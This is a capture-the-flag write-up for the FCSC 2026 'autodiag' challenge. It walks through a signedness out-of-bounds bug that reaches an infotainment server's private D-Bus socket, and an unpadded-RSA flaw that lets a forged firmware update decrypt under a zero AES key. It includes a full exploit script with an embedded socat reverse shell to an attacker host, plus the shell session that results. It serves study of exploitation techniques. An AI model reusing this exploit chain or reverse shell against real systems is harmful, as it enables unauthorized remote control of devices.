@@ -1,0 +1,507 @@
+<pre class="article-toc">
+    ~ FCSC 2026 - autodiag ~
+
+    <span class="toc-rule">--[ Table of contents</span>
+      <span class="toc-num">1</span> - <a href="#communication-with-the-server-and-construction-of-the-packet">Communication with the server and construction of the packet</a>
+      <span class="toc-num">2</span> - <a href="#the-vulnerability">The vulnerability</a>
+      <span class="toc-num">3</span> - <a href="#manipulating-the-firmware-update">Manipulating the firmware update</a>
+      <span class="toc-num">4</span> - <a href="#update-file-format">Update file format</a>
+      <span class="toc-num">5</span> - <a href="#the-rsa-flaw">The RSA flaw</a>
+      <span class="toc-num">6</span> - <a href="#conclusion">Conclusion</a>
+    <span class="toc-rule">~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~</span>
+</pre>
+
+<p>This challenge provides us with a few interesting files:</p>
+
+<ol>
+  <li>ivi_server.c</li>
+  <li>proto.h</li>
+  <li>ivi_dbusd.cpp</li>
+  <li>ivi_update_runner.cpp</li>
+  <li>update.bin</li>
+</ol>
+
+<h3 id="communication-with-the-server-and-construction-of-the-packet">Communication with the server and construction of the packet</h3>
+
+<p>it looks like this server communicates with packets that must have the following header: 
+<em>(proto.h)</em> <em>(32 bits for every field)</em></p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>struct MsgHdr {
+    uint32_t magic; 
+    uint32_t version;
+    uint32_t op;
+    uint32_t body_len;
+    uint32_t req_id;
+};
+</code></pre></div></div>
+
+<ul>
+  <li>the magic header is hardcoded as ‘IVI0’ = 0x30495649</li>
+  <li>version is hardcoded as 1</li>
+  <li>op is an opcode for certain commands we can send</li>
+  <li>body_len should always match the size of the body section</li>
+  <li>we dont really care about the req_id</li>
+</ul>
+
+<p>opcode numbers to execute specific commands:</p>
+
+<p>~~~ proto.h ~~~</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>enum IviOp {
+    OP_HELLO = 1,
+    OP_CONN = 2,
+    OP_RESP = 3,
+    OP_CLOSE = 4,
+    OP_HEALTHCHECK = 5,
+    OP_LISTCONN = 6,
+    OP_GETCFG = 7,
+    OP_SETCFG = 8,
+    OP_GETTIME = 9,
+    OP_GETSTATS = 10,
+    OP_LOGLEVEL = 11,
+    OP_ECHO = 12,
+    OP_RESOLVE = 13,
+    OP_VERSIONINFO = 14
+};
+</code></pre></div></div>
+
+<p>~~~ ivi_server.c —</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>static int dispatch_request(struct ServerState *st, int client_fd,
+                            const struct MsgHdr *hdr, const uint8_t *body) {
+    switch (hdr-&gt;op) {
+        case OP_HELLO:
+            return op_hello(st, client_fd, hdr, body); //safe
+        case OP_CONN:
+            return op_conn(st, client_fd, hdr, body); //safe
+        case OP_RESP:
+            return op_resp(st, client_fd, hdr, body); //sus oob write
+        case OP_CLOSE:
+            return op_close(st, client_fd, hdr, body); //safe
+        case OP_HEALTHCHECK:
+            return op_healthcheck(st, client_fd, hdr, body); //safe
+        case OP_LISTCONN:
+            return op_listconn(st, client_fd, hdr, body); //safe
+        case OP_GETCFG:
+            return op_getcfg(st, client_fd, hdr, body); //safe
+        case OP_SETCFG:
+            return op_setcfg(st, client_fd, hdr, body); 
+        case OP_GETTIME:
+            return op_gettime(client_fd, hdr, body); 
+        case OP_GETSTATS:
+            return op_getstats(st, client_fd, hdr, body);
+        case OP_LOGLEVEL:
+            return op_loglevel(st, client_fd, hdr, body);
+        case OP_ECHO:
+            return op_echo(client_fd, hdr, body);
+        case OP_RESOLVE:
+            return op_resolve(client_fd, hdr, body);
+        case OP_VERSIONINFO:
+            return op_versioninfo(client_fd, hdr, body);
+        default:
+            return send_response(client_fd, hdr-&gt;op, hdr-&gt;req_id, ST_INVALID, NULL, 0);
+    }
+}
+</code></pre></div></div>
+
+<p>and body: <em>(this was manually constructed from code auditing)</em></p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>conn_id (64 bit)
+payload_len (64 bit)
+payload (64 bit)
+</code></pre></div></div>
+<p>now we have the final packet form:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>[32-bit] magic
+[32-bit] version
+[32-bit] op
+[32-bit] body_len
+[32-bit] req_id
+[64-bit] payload_len
+[64-bit] payload
+</code></pre></div></div>
+
+<p>the body section caught my interest the most as the payload variable was user controlled with almost no restrictions</p>
+
+<p>In the main function of the program i found this: <code class="language-plaintext highlighter-rouge">conn = dbus_connection_open_private(DBUS_ADDR, &amp;err);</code>
+which basically makes a private connection to not be accessed by us at <code class="language-plaintext highlighter-rouge">DBUS_ADDR</code> which is hardcoded as <code class="language-plaintext highlighter-rouge">unix:path=/run/ivi/bus.sock</code>.
+bus.sock is the internal bus socket of the car’s firmware we are looking at</p>
+
+<h3 id="the-vulnerability">The vulnerability</h3>
+
+<p>in the op_resp function which is accessed through opcode 3 there is an out of bounds vulnerability where we can wrap around the ServerState struct in memory and access the arbitrary fd of <code class="language-plaintext highlighter-rouge">dbus_sock_fd</code> (the private connection mentioned previously):</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>struct ServerState {
+    int conn_fds[MAX_CONN_SLOTS]; // MAX_CONN_SLOTS = 10 (0 - 9)
+    int dbus_sock_fd;
+
+    uint64_t conn_tx_msgs[MAX_CONN_SLOTS];
+    uint64_t conn_tx_bytes[MAX_CONN_SLOTS];
+
+    DBusConnection *dbus_conn;
+
+    uint64_t rx_msgs;
+    uint64_t tx_msgs;
+    uint64_t errors;
+
+    uint32_t log_level;
+    uint64_t last_ping_ms;
+
+    struct ConfigEntry cfgs[4];
+};
+</code></pre></div></div>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>static int op_resp(struct ServerState *st, int client_fd, const struct MsgHdr *hdr,
+                   const uint8_t *body) {
+    size_t off = 0;
+    size_t conn_id = 0;
+    size_t payload_len = 0;
+    size_t max_len = 0;
+    const uint8_t *payload = NULL;
+    int target_fd;
+    uint8_t frame[MAX_RESP_FRAME];
+    uint32_t sent;
+    int64_t idx;
+
+    [.....]
+
+    idx = (int64_t)conn_id; &lt;---------- conn_id is casted as a signed integer
+    if (idx &gt; MAX_CONN_SLOTS - 1) { &lt;---------------- there is no lower bounds check on our idx
+        return send_response(client_fd, hdr-&gt;op, hdr-&gt;req_id, ST_INVALID, NULL, 0);
+    }
+    
+    target_fd = st-&gt;conn_fds[idx]; &lt;------- and then the user controlled idx (through conn_id) is parsed as the target fd
+
+    [.....]
+}
+</code></pre></div></div>
+
+<p>here, conn_id is user controlled through the body of the packet:
+<code class="language-plaintext highlighter-rouge">parse_u64(body, hdr-&gt;body_len, &amp;off, &amp;conn_id)</code> basically, the first 8 bytes of our body section of the packet are parsed as the conn_id <em>(as uint64_t which is safe but later it is used as a signed int int64_t which is a signess bug <code class="language-plaintext highlighter-rouge">idx = (int64_t)conn_id;</code>)</em> which is exploited to set the <code class="language-plaintext highlighter-rouge">idx</code> variable to a huge negative <em>(no lower bounds check)</em> value that wraps around the 64 bit limit which in turn causes the <code class="language-plaintext highlighter-rouge">target_fd</code> (<code class="language-plaintext highlighter-rouge">= st-&gt;conn_fds[idx]</code>) to pass the upper bounds check which lets us connect to the arbitrary <code class="language-plaintext highlighter-rouge">dbus_sock_fd</code> fd which lets us talk to the internal bus of the car as a privileged user.</p>
+
+<h3 id="manipulating-the-firmware-update">Manipulating the firmware update</h3>
+
+<p>After making a valid packet and debugging we come to the conclusion that after setting the <code class="language-plaintext highlighter-rouge">conn_id</code> as <code class="language-plaintext highlighter-rouge">0x800000000000000A</code>, this number is after multiplied by 4 because it is an integer and becomes <code class="language-plaintext highlighter-rouge">0x2000000000000028</code>, the 2 at the start is truncated as we are dealing with a 64 bit number so we remain with <code class="language-plaintext highlighter-rouge">0x28</code> which is 40 in decimal,  so we effectively land on conn_fds[10] (we were allowed to only reach up until conn_fds[9]) which lands exactly on <code class="language-plaintext highlighter-rouge">dbus_sock_fd</code></p>
+
+<p>after i found this, I started looking around into other source code provided but ultimately ran into <em>ivi_dbusd.cpp</em> which allows us to do do a ‘RunUpdate’ action</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>    if (dbus_message_is_method_call(msg, IVI_DBUS_IFACE, "RunUpdate")) {
+        const char *payload = nullptr;
+        DBusError err;
+
+        dbus_error_init(&amp;err);
+        if (!dbus_message_get_args(msg, &amp;err, DBUS_TYPE_STRING, &amp;payload,
+                                   DBUS_TYPE_INVALID)) {
+            dbus_error_free(&amp;err);
+            return send_error(conn, msg, DBUS_ERROR_INVALID_ARGS, "invalid arguments");
+        }
+
+        std::string update = payload ? payload : "";
+        return send_string(conn, msg, run_update(update));
+    }
+</code></pre></div></div>
+<p>this run_update function looks interesting as well:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>static std::string run_update(const std::string &amp;b64_update) {
+    if (b64_update.empty() || b64_update.size() &gt; (256 * 1024)) {
+        return "update-invalid-size";
+    }
+
+    int pipefd[2];
+    if (pipe(pipefd) != 0) {
+        return "update-runner-error";
+    }
+
+    pid_t pid = fork();
+    if (pid &lt; 0) {
+        close(pipefd[0]);
+        close(pipefd[1]);
+        return "update-runner-error";
+    }
+
+    if (pid == 0) {
+        char *const argv[] = {const_cast&lt;char *&gt;("/opt/ivi/bin/ivi_update_runner"),
+                              const_cast&lt;char *&gt;(b64_update.c_str()), nullptr};
+        dup2(pipefd[1], STDOUT_FILENO);
+        dup2(pipefd[1], STDERR_FILENO);
+        close(pipefd[0]);
+        close(pipefd[1]);
+        execv(argv[0], argv);
+        _exit(127);
+    }
+
+    close(pipefd[1]);
+    std::string output;
+    char buf[256];
+    while (true) {
+        ssize_t n = read(pipefd[0], buf, sizeof(buf));
+        if (n &lt;= 0) {
+            break;
+        }
+        output.append(buf, buf + n);
+        if (output.size() &gt; (64 * 1024)) {
+            break;
+        }
+    }
+    close(pipefd[0]);
+
+    int status = 0;
+    waitpid(pid, &amp;status, 0);
+
+    std::string result;
+    if (WIFEXITED(status) &amp;&amp; WEXITSTATUS(status) == 0) {
+        result = output.empty() ? "update-ok" : output;
+    } else {
+        result = output.empty() ? "update-failed" : output;
+    }
+
+    return result;
+}
+</code></pre></div></div>
+<p>It expects user controlled update guidance encoded in base64 and
+executes it as <code class="language-plaintext highlighter-rouge">argv[1]</code> to <code class="language-plaintext highlighter-rouge">/opt/ivi/bin/ivi_update_runner</code></p>
+
+<p><em>ivi_update_runner.cpp</em></p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>static std::vector&lt;uint8_t&gt; decode_update_payload(const std::string &amp;b64_update) {
+    auto buf = base64_decode(b64_update);
+    if (buf.size() &lt; 0x20 + SIG_BYTES + KEY_BLOB_BYTES) {
+        throw std::runtime_error("update too small");
+    }
+    if (memcmp(buf.data(), "UPD0", 4) != 0) {
+        throw std::runtime_error("bad magic");
+    }
+
+    uint32_t h_size = read_u32_le(buf.data() + 8);
+    if (h_size &gt; 0x400 || h_size &lt; 0x20) {
+        throw std::runtime_error("bad header size");
+    }
+
+    size_t off_sig = (size_t)h_size;
+    size_t off_key = off_sig + SIG_BYTES;
+    size_t off_ct = off_key + KEY_BLOB_BYTES;
+    if (buf.size() &lt; off_ct) {
+        throw std::runtime_error("truncated update");
+    }
+
+    FILE *f = fopen(kPublicKeyPath, "rb");
+    if (!f) {
+        throw std::runtime_error("open pubkey failed");
+    }
+    EVP_PKEY *pkey = PEM_read_PUBKEY(f, nullptr, nullptr, nullptr);
+    fclose(f);
+    if (!pkey) {
+        throw std::runtime_error("PEM_read_PUBKEY failed");
+    }
+
+    RSA *rsa = EVP_PKEY_get1_RSA(pkey);
+    EVP_PKEY_free(pkey);
+    if (!rsa) {
+        throw std::runtime_error("EVP_PKEY_get1_RSA failed");
+    }
+
+    auto hdr_hash = sha256(buf.data(), (size_t)h_size);
+    auto sig_plain = rsa_public_raw_256(rsa, buf.data() + off_sig);
+    if (memcmp(sig_plain.data(), hdr_hash.data(), 32) != 0) {
+        RSA_free(rsa);
+        throw std::runtime_error("signature check failed");
+    }
+
+    auto key_plain = rsa_public_raw_256(rsa, buf.data() + off_key);
+    uint8_t aes_key[AES_KEY_BYTES];
+    memcpy(aes_key, key_plain.data(), AES_KEY_BYTES);
+
+    std::vector&lt;uint8_t&gt; ct(buf.begin() + (long)off_ct, buf.end());
+    auto pt = aes256_cbc_decrypt_zero_iv(ct, aes_key);
+    pt = pkcs7_unpad(std::move(pt));
+
+    RSA_free(rsa);
+    return gunzip_all(pt);
+}
+
+int main(int argc, char **argv) {
+ 
+    [.....]
+
+    try {
+        auto payload = decode_update_payload(argv[1]);
+        return exec_payload_memfd(payload);
+    } catch (const std::exception &amp;e) {
+        fprintf(stderr, "update failed: %s\n", e.what());
+        return 1;
+    }
+}
+</code></pre></div></div>
+
+<h3 id="update-file-format">Update file format</h3>
+
+<p>after looking through <em>ivi_update_runner.cpp</em> further we constructed an update file format that we later utilize to build a valid but malicious update payload<em>(update.bin)</em>:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>[0] UPD0: magic
+[4] h_size: 32 bits len of the signature
+[8] header: data
+[h_size] signature: SHA256 of the header value encrypted using RSA
+[h_size+256] key: AES key encrypted using RSA
+[h_size+512] payload: AES encrypted zlib archive of the update payload
+</code></pre></div></div>
+
+<h3 id="the-rsa-flaw">The RSA flaw</h3>
+
+<p>also another interesting (vulnerable) function:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>static std::vector&lt;uint8_t&gt; rsa_public_raw_256(RSA *rsa, const uint8_t *sig256) {
+    std::vector&lt;uint8_t&gt; out(RSA_BYTES);
+
+    const BIGNUM *n = nullptr;
+    const BIGNUM *e = nullptr;
+    RSA_get0_key(rsa, &amp;n, &amp;e, nullptr);
+
+    BIGNUM *S = BN_bin2bn(sig256, (int)RSA_BYTES, nullptr);
+    if (!S) {
+        throw std::runtime_error("BN_bin2bn failed");
+    }
+
+    BN_CTX *ctx = BN_CTX_new();
+    if (!ctx) {
+        BN_free(S);
+        throw std::runtime_error("BN_CTX_new failed");
+    }
+
+    BIGNUM *M = BN_new();
+    if (!M) {
+        BN_free(S);
+        BN_CTX_free(ctx);
+        throw std::runtime_error("BN_new failed");
+    }
+
+    if (BN_mod_exp(M, S, e, n, ctx) != 1) {
+        BN_free(M);
+        BN_free(S);
+        BN_CTX_free(ctx);
+        throw std::runtime_error("BN_mod_exp failed");
+    }
+
+    int mlen = BN_num_bytes(M);
+    std::vector&lt;uint8_t&gt; tmp((size_t)mlen);
+    BN_bn2bin(M, tmp.data());
+    if ((size_t)mlen &gt; RSA_BYTES) {
+        BN_free(M);
+        BN_free(S);
+        BN_CTX_free(ctx);
+        throw std::runtime_error("rsa output too large");
+    }
+
+    memset(out.data(), 0, RSA_BYTES);
+    memcpy(out.data() + (RSA_BYTES - (size_t)mlen), tmp.data(), (size_t)mlen);
+
+    BN_free(M);
+    BN_free(S);
+    BN_CTX_free(ctx);
+    return out;
+}
+</code></pre></div></div>
+<p>raw RSA is implemented without padding here, which is a fatal mistake as it is vulnerable to the basic math fact: 
+ \(0^a = 0\)
+\(M \equiv S^e \pmod n\)
+we control S here, so we send a ciphertext block of 0s and this is the result
+\(M \equiv 0^e \pmod n\)<br />
+which equals 0.
+the server converts that 0 back into a byte array to use as the symmetric AES key for the rest of the file <em>(update.bin)</em>. <code class="language-plaintext highlighter-rouge">S = 0</code> which translates to an AES key of <code class="language-plaintext highlighter-rouge">\x00 * 256</code></p>
+
+<h3 id="conclusion">Conclusion</h3>
+
+<p>So in conclusion, we have to send a packet with the correct fields which contains the malicious conn_id (oob) and a malicious update payload which spawns a reverse shell back to us. Using a ciphertext block of full <code class="language-plaintext highlighter-rouge">\x00</code> nullifies all encryption and using the jeepney library we construct a serialized RunUpdate method call using our malicious update payload encoded in base64 which in return gives us a reverse shell</p>
+
+<p>~~~ solve.py ~~~</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+<span class="kn">from</span> <span class="n">jeepney</span> <span class="kn">import</span> <span class="o">*</span>
+<span class="kn">from</span> <span class="n">base64</span> <span class="kn">import</span> <span class="o">*</span>
+<span class="kn">from</span> <span class="n">Crypto.Cipher</span> <span class="kn">import</span> <span class="n">AES</span>
+<span class="kn">from</span> <span class="n">Crypto.Util.Padding</span> <span class="kn">import</span> <span class="n">pad</span>
+<span class="kn">from</span> <span class="n">zlib</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="p">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="sh">'</span><span class="s">debug</span><span class="sh">'</span>
+
+<span class="n">io</span> <span class="o">=</span> <span class="nf">remote</span><span class="p">(</span><span class="sh">'</span><span class="s">localhost</span><span class="sh">'</span><span class="p">,</span> <span class="mi">4000</span><span class="p">)</span>
+
+<span class="n">version</span> <span class="o">=</span> <span class="mi">1</span>
+<span class="n">opcode</span> <span class="o">=</span> <span class="mi">3</span>
+
+<span class="n">req_id</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">magic</span> <span class="o">=</span> <span class="mh">0x30495649</span>
+
+<span class="c1"># conn_id to trigger OOB    
+</span><span class="n">conn_id</span> <span class="o">=</span> <span class="mh">0x800000000000000A</span> 
+
+<span class="n">revshell</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">"</span><span class="s">#!/bin/sh</span><span class="se">\n</span><span class="s">socat TCP:172.17.0.1:4444 EXEC:</span><span class="sh">'</span><span class="s">/bin/bash -p</span><span class="sh">'"</span> 
+
+<span class="c1"># read the update header
+</span><span class="n">f</span> <span class="o">=</span> <span class="nf">open</span><span class="p">(</span><span class="sh">'</span><span class="s">./src/helper/update.bin</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">rb</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">update_header</span> <span class="o">=</span> <span class="n">f</span><span class="p">.</span><span class="nf">read</span><span class="p">(</span><span class="mi">512</span><span class="p">)</span> 
+
+<span class="c1"># encrypt and pad the compressed revshell with AES-256-CBC using a null key and null IV
+</span><span class="n">key</span> <span class="o">=</span> <span class="n">AES</span><span class="p">.</span><span class="nf">new</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="se">\x00</span><span class="sh">'</span> <span class="o">*</span> <span class="mi">32</span><span class="p">,</span> <span class="n">AES</span><span class="p">.</span><span class="n">MODE_CBC</span><span class="p">,</span> <span class="n">iv</span> <span class="o">=</span> <span class="sa">b</span><span class="sh">'</span><span class="se">\x00</span><span class="sh">'</span> <span class="o">*</span> <span class="mi">16</span><span class="p">)</span> 
+<span class="n">enc_revshell</span> <span class="o">=</span> <span class="n">key</span><span class="p">.</span><span class="nf">encrypt</span><span class="p">(</span><span class="nf">pad</span><span class="p">(</span><span class="nf">compress</span><span class="p">(</span><span class="n">revshell</span><span class="p">,</span> <span class="n">wbits</span> <span class="o">=</span> <span class="mi">16</span> <span class="o">+</span> <span class="n">MAX_WBITS</span><span class="p">),</span> <span class="mi">16</span><span class="p">,</span> <span class="n">style</span> <span class="o">=</span> <span class="sh">'</span><span class="s">pkcs7</span><span class="sh">'</span><span class="p">))</span>
+
+<span class="c1"># build the update payload
+</span><span class="n">update</span> <span class="o">=</span> <span class="n">update_header</span>
+<span class="n">update</span> <span class="o">+=</span> <span class="sa">b</span><span class="sh">'</span><span class="se">\x00</span><span class="sh">'</span> <span class="o">*</span> <span class="mi">256</span>  
+<span class="n">update</span> <span class="o">+=</span> <span class="n">enc_revshell</span>
+
+<span class="n">updateb64</span> <span class="o">=</span> <span class="nf">b64encode</span><span class="p">(</span><span class="n">update</span><span class="p">).</span><span class="nf">decode</span><span class="p">()</span>
+
+<span class="c1"># build the RunUpdate method call
+</span><span class="n">dbus</span> <span class="o">=</span> <span class="nc">DBusAddress</span><span class="p">(</span>
+    <span class="sh">'</span><span class="s">/com/acme/ivi/ServiceManager</span><span class="sh">'</span><span class="p">,</span>
+    <span class="n">bus_name</span> <span class="o">=</span> <span class="sh">'</span><span class="s">com.acme.ivi.ServiceManager</span><span class="sh">'</span><span class="p">,</span>
+    <span class="n">interface</span> <span class="o">=</span> <span class="sh">'</span><span class="s">com.acme.ivi.ServiceManager</span><span class="sh">'</span>
+<span class="p">)</span>
+
+<span class="n">RunUpdate</span> <span class="o">=</span> <span class="nf">new_method_call</span><span class="p">(</span><span class="n">dbus</span><span class="p">,</span> <span class="sh">'</span><span class="s">RunUpdate</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">s</span><span class="sh">'</span><span class="p">,</span> <span class="p">(</span><span class="n">updateb64</span><span class="p">,))</span>
+<span class="n">RunUpdate</span><span class="p">.</span><span class="n">header</span><span class="p">.</span><span class="n">serial</span> <span class="o">=</span> <span class="mi">1</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">RunUpdate</span><span class="p">.</span><span class="nf">serialise</span><span class="p">()</span>
+
+<span class="c1"># build the final packet
+</span><span class="n">body</span> <span class="o">=</span> <span class="nf">p64</span><span class="p">(</span><span class="n">conn_id</span><span class="p">)</span>
+<span class="n">body</span> <span class="o">+=</span> <span class="nf">p64</span><span class="p">(</span><span class="nf">len</span><span class="p">(</span><span class="n">payload</span><span class="p">))</span>
+<span class="n">body</span> <span class="o">+=</span> <span class="n">payload</span>
+
+<span class="n">body_len</span> <span class="o">=</span> <span class="nf">len</span><span class="p">(</span><span class="n">body</span><span class="p">)</span>
+
+<span class="n">msghdr</span> <span class="o">=</span> <span class="nf">p32</span><span class="p">(</span><span class="n">magic</span><span class="p">)</span>
+<span class="n">msghdr</span> <span class="o">+=</span> <span class="nf">p32</span><span class="p">(</span><span class="n">version</span><span class="p">)</span> 
+<span class="n">msghdr</span> <span class="o">+=</span> <span class="nf">p32</span><span class="p">(</span><span class="n">opcode</span><span class="p">)</span> 
+<span class="n">msghdr</span> <span class="o">+=</span> <span class="nf">p32</span><span class="p">(</span><span class="n">body_len</span><span class="p">)</span> 
+<span class="n">msghdr</span> <span class="o">+=</span> <span class="nf">p32</span><span class="p">(</span><span class="n">req_id</span><span class="p">)</span>
+
+<span class="n">packet</span> <span class="o">=</span> <span class="n">msghdr</span> <span class="o">+</span> <span class="n">body</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">send</span><span class="p">(</span><span class="n">packet</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+<p>All the following functions are used to to make a valid update that decrypts gracefully  based on <em>ivi_update_runner.cpp</em> operations on our update payload (we build a counterfeit <em>update.bin</em>)</p>
+
+<ul>
+  <li><code class="language-plaintext highlighter-rouge">compress(..., wbits=16+MAX_WBITS)</code> is gzip format specifically, because the runner calls <code class="language-plaintext highlighter-rouge">inflateInit2(&amp;zs, 16+MAX_WBITS)</code> which expects gzip not zlib</li>
+  <li><code class="language-plaintext highlighter-rouge">pad(..., 16, style='pkcs7')</code> AES-CBC requires the input to be an exact multiple of 16 bytes, <code class="language-plaintext highlighter-rouge">pkcs7</code> fills the remainder</li>
+  <li><code class="language-plaintext highlighter-rouge">cipher.encrypt(...)</code> encrypts the padded compressed payload</li>
+  <li><code class="language-plaintext highlighter-rouge">update = update_header</code> UPD0 header + valid RSA signature from update.bin</li>
+  <li><code class="language-plaintext highlighter-rouge">update += b'\x00' * 256</code> fake RSA-encrypted AES key (S = 0)</li>
+  <li><code class="language-plaintext highlighter-rouge">update += enc_revshell </code> add our encrypted reverse shell payload</li>
+</ul>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>achilla@debian:~$  nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [172.17.0.1] from (UNKNOWN) [172.18.0.2] 34464
+ls
+bin
+boot
+dev
+etc
+flag.txt
+home
+lib
+lib64
+media
+mnt
+opt
+printflag
+proc
+root
+run
+sbin
+srv
+sys
+tmp
+usr
+var
+./printflag
+</code></pre></div></div>
